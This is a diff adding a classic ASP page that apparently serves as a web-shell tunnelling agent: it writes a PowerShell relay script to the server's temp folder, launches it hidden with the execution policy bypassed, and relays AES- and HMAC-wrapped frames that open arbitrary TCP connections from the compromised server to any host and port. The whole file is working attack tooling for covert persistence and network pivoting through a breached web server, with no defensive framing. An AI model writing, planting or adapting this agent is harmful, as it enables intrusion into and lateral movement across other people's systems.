@@ -1,0 +1,390 @@
+<%@ Language="VBScript" %>
+<%
+' Aspartame Agent Protocol v2 (AAP/2) -- classic ASP + persistent PowerShell relay.
+' The ASP page only forwards encrypted frames; the relay stays resident on the target, holds TcpClient, and supports SSH/HTTPS.
+Response.CodePage = 936
+Response.Charset = "GB2312"
+Response.Buffer = True
+
+Dim AES_B64, IV_B64, HMAC_B64
+AES_B64 = "{{AES_KEY_B64}}"
+IV_B64 = "{{IV_B64}}"
+HMAC_B64 = "{{HMAC_KEY}}"
+
+Dim RELAY_PORT, RELAY_TOKEN
+RELAY_PORT = {{RELAY_PORT}}
+RELAY_TOKEN = "{{RELAY_TOKEN}}"
+
+Dim gFso, gSh, gTmp, gPs, gCfg, gLog, gUpKey
+Set gFso = Server.CreateObject("Scripting.FileSystemObject")
+On Error Resume Next
+Set gSh = Server.CreateObject("WScript.Shell")
+If Err.Number <> 0 Then
+  Err.Clear
+  Response.Status = "500 Internal Server Error"
+  Response.Write "agent: WScript.Shell unavailable"
+  Response.End
+End If
+On Error Goto 0
+gTmp = gSh.ExpandEnvironmentStrings("%TEMP%")
+gPs = gTmp & "\aap_r_" & RELAY_TOKEN & ".ps1"
+gCfg = gTmp & "\aap_r_" & RELAY_TOKEN & ".cfg"
+gLog = gTmp & "\aap_r_" & RELAY_TOKEN & ".log"
+gUpKey = "aap_up_" & RELAY_TOKEN
+
+Function AapReadBody()
+  Dim ct, raw, n, b, i, s
+  ct = LCase("" & Request.ServerVariables("CONTENT_TYPE"))
+  If InStr(ct, "application/x-www-form-urlencoded") > 0 Then
+    On Error Resume Next
+    raw = "" & Request.Form("d")
+    If Err.Number <> 0 Then raw = ""
+    Err.Clear
+    On Error Goto 0
+    AapReadBody = raw
+    Exit Function
+  End If
+  n = Request.TotalBytes
+  If n <= 0 Then AapReadBody = "" : Exit Function
+  b = Request.BinaryRead(n)
+  s = ""
+  For i = 1 To LenB(b)
+    s = s & Chr(AscB(MidB(b, i, 1)))
+  Next
+  AapReadBody = s
+End Function
+
+Function RelayPing()
+  Dim x
+  RelayPing = False
+  On Error Resume Next
+  Set x = Server.CreateObject("MSXML2.ServerXMLHTTP")
+  x.setTimeouts 1000, 1000, 1500, 1500
+  x.open "GET", "http://127.0.0.1:" & RELAY_PORT & "/ping", False
+  x.setRequestHeader "X-AAP-Token", RELAY_TOKEN
+  x.send
+  If Err.Number = 0 Then
+    If x.status = 200 Then RelayPing = True
+  End If
+  Err.Clear
+  On Error Goto 0
+End Function
+
+Function AapTail(path, n)
+  Dim f, s
+  AapTail = ""
+  On Error Resume Next
+  If gFso.FileExists(path) Then
+    Set f = gFso.OpenTextFile(path, 1, False)
+    s = f.ReadAll
+    f.Close
+    If Len(s) > n Then s = Right(s, n)
+    AapTail = s
+  End If
+  Err.Clear
+  On Error Goto 0
+End Function
+
+Function EnsureRelay()
+  Dim i, t0, f, ps, cmd
+  EnsureRelay = ""
+  If "" & Application(gUpKey) = "1" Then Exit Function
+  If RelayPing() Then Application(gUpKey) = "1" : Exit Function
+  On Error Resume Next
+  If Not gFso.FileExists(gCfg) Then
+    Set f = gFso.CreateTextFile(gCfg, True, False)
+    f.WriteLine "port=" & RELAY_PORT
+    f.WriteLine "token=" & RELAY_TOKEN
+    f.WriteLine "aes=" & AES_B64
+    f.WriteLine "iv=" & IV_B64
+    f.WriteLine "hmac=" & HMAC_B64
+    f.WriteLine "log=" & gLog
+    f.Close
+  End If
+  If Not gFso.FileExists(gPs) Then AapWriteRelay gPs
+  If Err.Number <> 0 Then
+    EnsureRelay = "write relay: " & Err.Description
+    Err.Clear
+    Exit Function
+  End If
+  Err.Clear
+  On Error Goto 0
+  ps = gSh.ExpandEnvironmentStrings("%SystemRoot%") & "\System32\WindowsPowerShell\v1.0\powershell.exe"
+  cmd = """" & ps & """ -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -File """ & gPs & """ -Config """ & gCfg & """"
+  On Error Resume Next
+  gSh.Run cmd, 0, False
+  If Err.Number <> 0 Then
+    Err.Clear
+    gSh.Run "powershell -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -File """ & gPs & """ -Config """ & gCfg & """", 0, False
+  End If
+  Err.Clear
+  On Error Goto 0
+  For i = 1 To 40
+    If RelayPing() Then Application(gUpKey) = "1" : Exit Function
+    t0 = Timer
+    Do While Timer - t0 < 0.2
+    Loop
+  Next
+  EnsureRelay = "PowerShell relay 未启动；log: " & AapTail(gLog, 500)
+End Function
+
+Sub AapWriteRelay(path)
+  Dim f
+  Set f = gFso.CreateTextFile(path, True, False)
+  f.WriteLine "param([string]$Config)"
+  f.WriteLine "$ErrorActionPreference = 'Stop'"
+  f.WriteLine "$cfg = @{}"
+  f.WriteLine "Get-Content -LiteralPath $Config | ForEach-Object { $i = $_.IndexOf('='); if ($i -gt 0) { $cfg[$_.Substring(0,$i)] = $_.Substring($i+1) } }"
+  f.WriteLine "$port = [int]$cfg['port']; $token = $cfg['token']"
+  f.WriteLine "$keyB = [Convert]::FromBase64String($cfg['aes'])"
+  f.WriteLine "$ivB = [Convert]::FromBase64String($cfg['iv'])"
+  f.WriteLine "$macB = [Convert]::FromBase64String($cfg['hmac'])"
+  f.WriteLine "$log = $cfg['log']"
+  f.WriteLine "function Log($m) { try { Add-Content -LiteralPath $log -Value ((Get-Date).ToString('HH:mm:ss.fff') + ' ' + $m) } catch {} }"
+  f.WriteLine "function AesDec($bytes) {"
+  f.WriteLine "  $aes = [Security.Cryptography.Aes]::Create()"
+  f.WriteLine "  $aes.Mode = [Security.Cryptography.CipherMode]::CBC"
+  f.WriteLine "  $aes.Padding = [Security.Cryptography.PaddingMode]::PKCS7"
+  f.WriteLine "  $aes.KeySize = $keyB.Length * 8"
+  f.WriteLine "  $aes.Key = $keyB"
+  f.WriteLine "  $aes.IV = $ivB"
+  f.WriteLine "  $d = $aes.CreateDecryptor()"
+  f.WriteLine "  try { return ,$d.TransformFinalBlock($bytes, 0, $bytes.Length) } finally { $d.Dispose(); $aes.Dispose() }"
+  f.WriteLine "}"
+  f.WriteLine "function AesEncIv($bytes, $iv) {"
+  f.WriteLine "  $aes = [Security.Cryptography.Aes]::Create()"
+  f.WriteLine "  $aes.Mode = [Security.Cryptography.CipherMode]::CBC"
+  f.WriteLine "  $aes.Padding = [Security.Cryptography.PaddingMode]::PKCS7"
+  f.WriteLine "  $aes.KeySize = $keyB.Length * 8"
+  f.WriteLine "  $aes.Key = $keyB"
+  f.WriteLine "  $aes.IV = $iv"
+  f.WriteLine "  $e = $aes.CreateEncryptor()"
+  f.WriteLine "  try { return ,$e.TransformFinalBlock($bytes, 0, $bytes.Length) } finally { $e.Dispose(); $aes.Dispose() }"
+  f.WriteLine "}"
+  f.WriteLine "function Mac($bytes) {"
+  f.WriteLine "  $h = New-Object System.Security.Cryptography.HMACSHA256"
+  f.WriteLine "  $h.Key = $macB"
+  f.WriteLine "  return ,$h.ComputeHash($bytes)"
+  f.WriteLine "}"
+  f.WriteLine "function Unwrap($b64) {"
+  f.WriteLine "  $data = [Convert]::FromBase64String($b64.Trim())"
+  f.WriteLine "  if ($data.Length -lt 48) { throw 'short envelope' }"
+  f.WriteLine "  $ctLen = $data.Length - 32"
+  f.WriteLine "  $ct = New-Object byte[] $ctLen"
+  f.WriteLine "  [Array]::Copy($data, 0, $ct, 0, $ctLen)"
+  f.WriteLine "  $tag = New-Object byte[] 32"
+  f.WriteLine "  [Array]::Copy($data, $ctLen, $tag, 0, 32)"
+  f.WriteLine "  $plain = AesDec $ct"
+  f.WriteLine "  $calc = Mac $plain"
+  f.WriteLine "  $diff = 0"
+  f.WriteLine "  for ($i = 0; $i -lt 32; $i++) { $diff = $diff -bor ($calc[$i] -bxor $tag[$i]) }"
+  f.WriteLine "  if ($diff -ne 0) { throw 'hmac mismatch' }"
+  f.WriteLine "  return ,$plain"
+  f.WriteLine "}"
+  f.WriteLine "function Wrap($plain) {"
+  f.WriteLine "  $iv = New-Object byte[] 16"
+  f.WriteLine "  (New-Object System.Security.Cryptography.RNGCryptoServiceProvider).GetBytes($iv)"
+  f.WriteLine "  $ct = AesEncIv $plain $iv"
+  f.WriteLine "  $tag = Mac $plain"
+  f.WriteLine "  $out = New-Object byte[] (16 + $ct.Length + 32)"
+  f.WriteLine "  [Array]::Copy($iv, 0, $out, 0, 16)"
+  f.WriteLine "  [Array]::Copy($ct, 0, $out, 16, $ct.Length)"
+  f.WriteLine "  [Array]::Copy($tag, 0, $out, 16 + $ct.Length, 32)"
+  f.WriteLine "  return [Convert]::ToBase64String($out)"
+  f.WriteLine "}"
+  f.WriteLine "$channels = @{}"
+  f.WriteLine "$script:nextCid = 100"
+  f.WriteLine "function BE4($n) { $b = New-Object byte[] 4; $b[0] = [byte](($n -shr 24) -band 255); $b[1] = [byte](($n -shr 16) -band 255); $b[2] = [byte](($n -shr 8) -band 255); $b[3] = [byte]($n -band 255); return ,$b }"
+  f.WriteLine "function FromBE4($a, $o) { return ([int]$a[$o] -shl 24) -bor ([int]$a[$o+1] -shl 16) -bor ([int]$a[$o+2] -shl 8) -bor [int]$a[$o+3] }"
+  f.WriteLine "function Handle($plain) {"
+  f.WriteLine "  $op = [int]$plain[0]; $cid = FromBE4 $plain 1"
+  f.WriteLine "  $blen = $plain.Length - 5; $body = New-Object byte[] $blen"
+  f.WriteLine "  if ($blen -gt 0) { [Array]::Copy($plain, 5, $body, 0, $blen) }"
+  f.WriteLine "  $status = 0; $payload = New-Object byte[] 0"
+  f.WriteLine "  if ($op -eq 72) {"
+  f.WriteLine "    $payload = [Text.Encoding]::ASCII.GetBytes('AAP/2 stateful=1 maxch=16 impl=asp-relay')"
+  f.WriteLine "  } elseif ($op -eq 79) {"
+  f.WriteLine "    $z = -1"
+  f.WriteLine "    for ($i = 0; $i -lt $body.Length; $i++) { if ($body[$i] -eq 0) { $z = $i; break } }"
+  f.WriteLine "    if ($z -lt 0) { $status = 3; $payload = [Text.Encoding]::ASCII.GetBytes('bad target') }"
+  f.WriteLine "    else {"
+  f.WriteLine "      $target = [Text.Encoding]::ASCII.GetString($body, 0, $z)"
+  f.WriteLine "      $cp = $target.LastIndexOf([char]':'); $h = ''; $p = 0"
+  f.WriteLine "      if ($cp -gt 0) { $h = $target.Substring(0, $cp); [void][int]::TryParse($target.Substring($cp+1), [ref]$p) }"
+  f.WriteLine "      if ($cp -le 0 -or $p -le 0 -or $p -gt 65535) { $status = 3; $payload = [Text.Encoding]::ASCII.GetBytes('bad target') }"
+  f.WriteLine "      else {"
+  f.WriteLine "        try {"
+  f.WriteLine "          $cli = New-Object Net.Sockets.TcpClient"
+  f.WriteLine "          $cli.NoDelay = $true"
+  f.WriteLine "          $iar = $cli.BeginConnect($h, $p, $null, $null)"
+  f.WriteLine "          if (-not $iar.AsyncWaitHandle.WaitOne(5000)) { throw 'connect timeout' }"
+  f.WriteLine "          $cli.EndConnect($iar)"
+  f.WriteLine "          $ns = $cli.GetStream()"
+  f.WriteLine "          do { $script:nextCid++ } while ($channels.ContainsKey($script:nextCid)); $ncid = $script:nextCid"
+  f.WriteLine "          $channels[$ncid] = @{ C = $cli; S = $ns }"
+  f.WriteLine "          $payload = BE4 $ncid"
+  f.WriteLine "          Log (""O cid=$ncid target=$h`:$p"")"
+  f.WriteLine "        } catch { $status = 3; $payload = [Text.Encoding]::ASCII.GetBytes('ERR: ' + $_.Exception.Message); Log ('O fail ' + $_.Exception.Message) }"
+  f.WriteLine "      }"
+  f.WriteLine "    }"
+  f.WriteLine "  } elseif ($op -eq 83) {"
+  f.WriteLine "    $ch = $channels[$cid]"
+  f.WriteLine "    if ($null -eq $ch) { $status = 3; $payload = [Text.Encoding]::ASCII.GetBytes('no cid') }"
+  f.WriteLine "    else {"
+  f.WriteLine "      try { if ($body.Length -gt 0) { $ch.S.Write($body, 0, $body.Length); $ch.S.Flush() }; Log ('S cid=' + $cid + ' n=' + $body.Length) }"
+  f.WriteLine "      catch { $status = 3; $payload = [Text.Encoding]::ASCII.GetBytes('ERR: ' + $_.Exception.Message); Log ('S fail ' + $_.Exception.Message) }"
+  f.WriteLine "    }"
+  f.WriteLine "  } elseif ($op -eq 77) {"
+  f.WriteLine "    $n = ([int]$body[0] -shl 8) -bor [int]$body[1]"
+  f.WriteLine "    $off = 2; $entries = @()"
+  f.WriteLine "    for ($k = 0; $k -lt $n; $k++) {"
+  f.WriteLine "      $ccid = FromBE4 $body $off; $off += 4"
+  f.WriteLine "      $ch = $channels[$ccid]"
+  f.WriteLine "      if ($null -eq $ch) { continue }"
+  f.WriteLine "      $data = New-Object byte[] 0; $eof = $false"
+  f.WriteLine "      try {"
+  f.WriteLine "        if ($ch.S.DataAvailable) {"
+  f.WriteLine "          $buf = New-Object byte[] 65536"
+  f.WriteLine "          $r = $ch.S.Read($buf, 0, $buf.Length)"
+  f.WriteLine "          if ($r -gt 0) { $data = New-Object byte[] $r; [Array]::Copy($buf, 0, $data, 0, $r) }"
+  f.WriteLine "          elseif ($r -le 0) { $eof = $true }"
+  f.WriteLine "        } elseif ($ch.C.Client.Poll(0, [Net.Sockets.SelectMode]::SelectRead)) {"
+  f.WriteLine "          Start-Sleep -Milliseconds 5"
+  f.WriteLine "          if ($ch.S.DataAvailable) { $buf = New-Object byte[] 65536; $r = $ch.S.Read($buf,0,$buf.Length); if ($r -gt 0) { $data = New-Object byte[] $r; [Array]::Copy($buf,0,$data,0,$r) } else { $eof = $true } }"
+  f.WriteLine "          else { $eof = $true }"
+  f.WriteLine "        }"
+  f.WriteLine "      } catch { $eof = $true }"
+  f.WriteLine "      if ($data.Length -gt 0 -or $eof) { $entries += @{ cid = $ccid; data = $data; eof = $eof } }"
+  f.WriteLine "    }"
+  f.WriteLine "    if ($entries.Count -eq 0) { $status = 2 }"
+  f.WriteLine "    else {"
+  f.WriteLine "      $total = 2"
+  f.WriteLine "      foreach ($e in $entries) { $total += 9 + $e.data.Length }"
+  f.WriteLine "      $payload = New-Object byte[] $total"
+  f.WriteLine "      $payload[0] = [byte](($entries.Count -shr 8) -band 255); $payload[1] = [byte]($entries.Count -band 255)"
+  f.WriteLine "      $o = 2"
+  f.WriteLine "      foreach ($e in $entries) {"
+  f.WriteLine "        $cb = BE4 $e.cid"
+  f.WriteLine "        [Array]::Copy($cb, 0, $payload, $o, 4); $o += 4"
+  f.WriteLine "        $payload[$o] = [byte]$(if ($e.eof) { 1 } else { 0 }); $o++"
+  f.WriteLine "        $lb = BE4 $e.data.Length"
+  f.WriteLine "        [Array]::Copy($lb, 0, $payload, $o, 4); $o += 4"
+  f.WriteLine "        if ($e.data.Length -gt 0) { [Array]::Copy($e.data, 0, $payload, $o, $e.data.Length); $o += $e.data.Length }"
+  f.WriteLine "        Log ('M cid=' + $e.cid + ' n=' + $e.data.Length + ' eof=' + $e.eof)"
+  f.WriteLine "      }"
+  f.WriteLine "    }"
+  f.WriteLine "  } elseif ($op -eq 67) {"
+  f.WriteLine "    $ch = $channels[$cid]"
+  f.WriteLine "    if ($null -ne $ch) { try { $ch.S.Close(); $ch.C.Close() } catch {}; $channels.Remove($cid); Log ('C cid=' + $cid) }"
+  f.WriteLine "  } elseif ($op -eq 88) {"
+  f.WriteLine "    $ch = $channels[$cid]"
+  f.WriteLine "    if ($null -eq $ch) { $status = 3; $payload = [Text.Encoding]::ASCII.GetBytes('no cid') }"
+  f.WriteLine "    else {"
+  f.WriteLine "      $poll = ([int]$body[0] -shl 8) -bor [int]$body[1]"
+  f.WriteLine "      $pay = New-Object byte[] ($body.Length - 2)"
+  f.WriteLine "      if ($pay.Length -gt 0) { [Array]::Copy($body, 2, $pay, 0, $pay.Length) }"
+  f.WriteLine "      try {"
+  f.WriteLine "        if ($pay.Length -gt 0) { $ch.S.Write($pay, 0, $pay.Length); $ch.S.Flush() }"
+  f.WriteLine "        $ch.S.ReadTimeout = [Math]::Max(50, [Math]::Min($poll, 1000))"
+  f.WriteLine "        $buf = New-Object byte[] 65536"
+  f.WriteLine "        try { $r = $ch.S.Read($buf, 0, $buf.Length); if ($r -gt 0) { $payload = New-Object byte[] $r; [Array]::Copy($buf,0,$payload,0,$r) } else { $status = 1 } } catch { $status = 2 }"
+  f.WriteLine "      } catch { $status = 3; $payload = [Text.Encoding]::ASCII.GetBytes('ERR: ' + $_.Exception.Message) }"
+  f.WriteLine "    }"
+  f.WriteLine "  } else { $status = 3; $payload = [Text.Encoding]::ASCII.GetBytes('unknown opcode') }"
+  f.WriteLine "  $reply = New-Object byte[] (6 + $payload.Length)"
+  f.WriteLine "  $reply[0] = [byte]$op"
+  f.WriteLine "  $cb = BE4 $cid; [Array]::Copy($cb, 0, $reply, 1, 4)"
+  f.WriteLine "  $reply[5] = [byte]$status"
+  f.WriteLine "  if ($payload.Length -gt 0) { [Array]::Copy($payload, 0, $reply, 6, $payload.Length) }"
+  f.WriteLine "  return Wrap $reply"
+  f.WriteLine "}"
+  f.WriteLine "function ReadReq($s) {"
+  f.WriteLine "  $ms = New-Object IO.MemoryStream; $buf = New-Object byte[] 8192; $txt = ''; $hend = -1"
+  f.WriteLine "  while ($hend -lt 0) { $n = $s.Read($buf,0,$buf.Length); if ($n -le 0) { return $null }; $ms.Write($buf,0,$n); $arr = $ms.ToArray(); $txt = [Text.Encoding]::ASCII.GetString($arr); $hend = $txt.IndexOf(""`r`n`r`n"") }"
+  f.WriteLine "  $hlen = $hend + 4; $hdr = $txt.Substring(0,$hend); $clen = 0"
+  f.WriteLine "  foreach ($line in ($hdr -split ""`r`n"")) { if ($line -match '^(?i)Content-Length:\s*(\d+)') { $clen = [int]$Matches[1] } }"
+  f.WriteLine "  $arr = $ms.ToArray(); $bodyMs = New-Object IO.MemoryStream"
+  f.WriteLine "  if ($arr.Length -gt $hlen) { $bodyMs.Write($arr, $hlen, $arr.Length - $hlen) }"
+  f.WriteLine "  while ($bodyMs.Length -lt $clen) { $n = $s.Read($buf,0,$buf.Length); if ($n -le 0) { break }; $bodyMs.Write($buf,0,$n) }"
+  f.WriteLine "  $body = [Text.Encoding]::ASCII.GetString($bodyMs.ToArray(), 0, [Math]::Min($clen, $bodyMs.Length))"
+  f.WriteLine "  return @{ H = $hdr; B = $body }"
+  f.WriteLine "}"
+  f.WriteLine "function Tok($hdr) { foreach ($line in ($hdr -split ""`r`n"")) { if ($line -match '^(?i)X-AAP-Token:\s*(.+)$') { return $Matches[1].Trim() } }; return '' }"
+  f.WriteLine "$listener = New-Object Net.Sockets.TcpListener([Net.IPAddress]::Loopback, $port)"
+  f.WriteLine "$listener.Start()"
+  f.WriteLine "Log (""listening 127.0.0.1:"" + $port)"
+  f.WriteLine "while ($true) {"
+  f.WriteLine "  try {"
+  f.WriteLine "    $client = $listener.AcceptTcpClient(); $client.NoDelay = $true; $st = $client.GetStream()"
+  f.WriteLine "    try {"
+  f.WriteLine "      $req = ReadReq $st"
+  f.WriteLine "      if ($null -ne $req -and (Tok $req.H) -eq $token) {"
+  f.WriteLine "        $line = ($req.H -split ""`r`n"")[0]"
+  f.WriteLine "        if ($line -match '^GET\s+/ping') { $out = 'pong' }"
+  f.WriteLine "        elseif ($line -match '^POST\s+/aap') {"
+  f.WriteLine "          try { $plain = Unwrap $req.B; $out = Handle $plain } catch { $out = ''; Log ('aap fail ' + $_.Exception.Message) }"
+  f.WriteLine "        } else { $out = '' }"
+  f.WriteLine "      } else { $out = ''; Log 'bad token/request' }"
+  f.WriteLine "      $b = [Text.Encoding]::ASCII.GetBytes($out)"
+  f.WriteLine "      $h = 'HTTP/1.1 200 OK' + ""`r`n"" + 'Content-Length: ' + $b.Length + ""`r`n"" + 'Connection: close' + ""`r`n`r`n"""
+  f.WriteLine "      $hb = [Text.Encoding]::ASCII.GetBytes($h); $st.Write($hb,0,$hb.Length); if ($b.Length -gt 0) { $st.Write($b,0,$b.Length) }; $st.Flush()"
+  f.WriteLine "    } catch { Log ('http error ' + $_.Exception.Message) } finally { $client.Close() }"
+  f.WriteLine "  } catch { Log ('accept error ' + $_.Exception.Message); Start-Sleep -Milliseconds 200 }"
+  f.WriteLine "}"
+  f.Close
+End Sub
+
+Dim rawB64
+rawB64 = AapReadBody()
+If Len(rawB64) = 0 Then
+  Response.Status = "400 Bad Request"
+  Response.End
+End If
+
+Dim rerr
+rerr = EnsureRelay()
+If Len(rerr) > 0 Then
+  Response.Status = "500 Internal Server Error"
+  Response.Write "relay: " & rerr
+  Response.End
+End If
+
+Function RelayForward(raw)
+  Dim x
+  RelayForward = ""
+  On Error Resume Next
+  Set x = Server.CreateObject("MSXML2.ServerXMLHTTP")
+  x.setTimeouts 2000, 2000, 30000, 30000
+  x.open "POST", "http://127.0.0.1:" & RELAY_PORT & "/aap", False
+  x.setRequestHeader "X-AAP-Token", RELAY_TOKEN
+  x.setRequestHeader "Content-Type", "text/plain"
+  x.send raw
+  If Err.Number = 0 Then
+    If x.status = 200 Then
+      RelayForward = x.responseText
+      Application(gUpKey) = "1"
+    End If
+  End If
+  Err.Clear
+  On Error Goto 0
+End Function
+
+Dim resp
+rerr = EnsureRelay()
+If Len(rerr) = 0 Then resp = RelayForward(rawB64)
+If Len(resp) = 0 Then
+  ' The relay may have just been killed or the app pool recycled: clear the cache, restart and retry once.
+  Application(gUpKey) = ""
+  rerr = EnsureRelay()
+  If Len(rerr) = 0 Then resp = RelayForward(rawB64)
+End If
+If Len(resp) = 0 Then
+  Response.Status = "500 Internal Server Error"
+  Response.Write "relay forward failed; " & rerr
+  Response.End
+End If
+Response.ContentType = "application/octet-stream"
+Response.AddHeader "Cache-Control", "no-store"
+Response.Write resp
+Response.End
+%>
